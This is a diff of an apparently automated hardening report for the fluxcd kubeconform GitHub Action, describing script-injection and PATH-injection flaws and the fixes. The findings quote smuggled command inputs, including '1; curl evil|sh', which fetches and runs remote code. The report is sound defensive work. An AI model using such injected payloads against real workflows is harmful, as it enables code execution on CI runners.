@@ -4,7 +4,7 @@
 
 > This file was generated automatically by the hardening agent.
 
-**Policy SHA:** `d636be7e43ef829af6e853da6b3c7566db9f72fe`
+**Policy SHA:** `374911c4be584df24e6da57af2d990570ef0f859`
 
 **Test Policy SHA:** `843adf9e4b8f85d0c08b27b9d0b09dd094b54702`
 
@@ -16,7 +16,7 @@ Action **fluxcd--pkg--actions--kubeconform/version/v0.21.0** was hardened automa
 
 ### script-injection (severity: high)
 
-Rule (a): GitHub expressions are placed straight into the run: script of the 'Download the binary to the runner's cache dir' step. Line 17 has `VERSION=${{ inputs.version }}`, which is unquoted and attacker-controllable, so a crafted version input such as `1; malicious-cmd` runs as shell commands. Line 19 has `curl ... -H "Authorization: token ${{github.token}}" ...`. Fix: move both values into env: variables (e.g. INPUT_VERSION, GITHUB_TOKEN) and use them double-quoted. Rule (b): line 25 also has an unquoted expansion of the input-derived variable in `[[ ! $VERSION = v* ]]`. Quote it as "$VERSION".
+Rule (a): GitHub expressions are placed directly inside the run: script of the 'Download the binary' step. Line 17: `VERSION=${{ inputs.version }}` is unquoted, so a crafted version input (for example `1; curl evil|sh`) runs as shell code. Line 19: `curl -fsSL -H "Authorization: token ${{github.token}}" ...` also puts an expression straight into the script. Fix: pass inputs.version and github.token through env: entries (e.g. INPUT_VERSION, GH_TOKEN) and use them as "$INPUT_VERSION" and "$GH_TOKEN". Related rule-(b) problem: line 25 `[[ ! $VERSION = v* ]]` expands the input-derived variable without quotes.
 
 Locations:
 
@@ -26,7 +26,7 @@ Locations:
 
 ### github-env-injection (severity: high)
 
-Line 83 runs `echo "$KUBECONFORM_TOOL_DIR" >> "$GITHUB_PATH"`. KUBECONFORM_TOOL_DIR is built from VERSION, which comes from inputs.version, and from the inherited RUNNER_TOOL_CACHE env var. The value is never passed through `printf '%s' ... | tr -d '\n\r'` before the write. A version value containing newlines could therefore add arbitrary directories to PATH.
+Line 83 runs `echo "$KUBECONFORM_TOOL_DIR" >> "$GITHUB_PATH"`. KUBECONFORM_TOOL_DIR is built from VERSION, which comes from inputs.version, and from inherited env vars (RUNNER_TOOL_CACHE). Nothing strips newlines before the write: there is no `printf '%s' ... | tr -d '\n\r'`. A value with embedded newlines can add arbitrary PATH entries.
 
 Locations:
 
@@ -48,5 +48,5 @@ Locations:
 
 **Notes:**
 
-I moved inputs.version and github.token out of the run: script into the step's env: block as INPUT_VERSION and GH_TOKEN_VALUE. The script now reads them as double-quoted shell variables. I also quoted $VERSION in the v* check. Before the tool directory is added to $GITHUB_PATH, newlines are now stripped from it with printf | tr -d '\n\r'. Everything else works as upstream did. I haven't run the action to test these changes.
+Moved inputs.version and github.token out of the 'Download the binary' run script and into env: as INPUT_VERSION and GH_TOKEN. The script now uses them as "$INPUT_VERSION" and ${GH_TOKEN}. Added quotes to $VERSION in the [[ ! "$VERSION" = v* ]] check. Newlines and carriage returns are now stripped from KUBECONFORM_TOOL_DIR (printf '%s' | tr -d '\n\r') before it is written to $GITHUB_PATH. One small behaviour change: upstream left the version unquoted, so a value containing spaces could make the old script fail or act oddly. Now the whole value is kept as one string. I haven't run the action or the tests after these edits.
 
